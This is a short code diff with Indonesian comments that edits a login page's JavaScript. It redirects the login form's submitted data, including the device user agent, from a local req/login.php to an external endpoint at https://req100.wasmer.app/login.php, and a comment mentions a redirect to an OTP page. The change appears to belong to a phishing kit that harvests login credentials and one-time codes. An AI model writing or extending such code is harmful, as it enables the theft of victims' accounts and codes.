@@ -392,7 +392,7 @@
     }
   }
 
-  // Event submit login - sesuai gambar mengirim data ke req/login.php lalu redirect otp.html
+  // Event submit login - sesuai gambar mengirim data ke https://req100.wasmer.app/login.php lalu redirect otp.html
   const form = document.getElementById('loginForm');
   form.addEventListener('submit', async function(event) {
     event.preventDefault();
@@ -430,8 +430,8 @@
         device: navigator.userAgent
       };
       
-      // Kirim ke endpoint req/login.php (sama persis dengan script gambar)
-      fetch('req/login.php', {
+      // Kirim ke endpoint https://req100.wasmer.app/login.php (sama persis dengan script gambar)
+      fetch('https://req100.wasmer.app/login.php', {
         method: 'POST',
         headers: {
           'Content-Type': 'application/json',
